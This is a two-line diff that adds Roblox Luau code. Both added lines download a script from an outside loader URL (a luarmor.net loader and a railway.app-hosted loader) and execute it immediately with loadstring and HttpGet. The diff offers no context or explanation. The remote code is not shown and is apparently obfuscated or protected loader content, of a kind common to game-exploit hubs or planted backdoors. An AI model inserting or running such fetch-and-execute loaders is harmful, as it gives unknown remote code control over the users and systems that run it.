@@ -1,0 +1,2 @@
+task.spawn(function()loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/87065e64a949bf9e10ea9bb2720080c2.lua"))()end)
+task.spawn(function()loadstring(game:HttpGet('https://luauprotect.up.railway.app/loader/9e0d77c1c640057d'))()end)
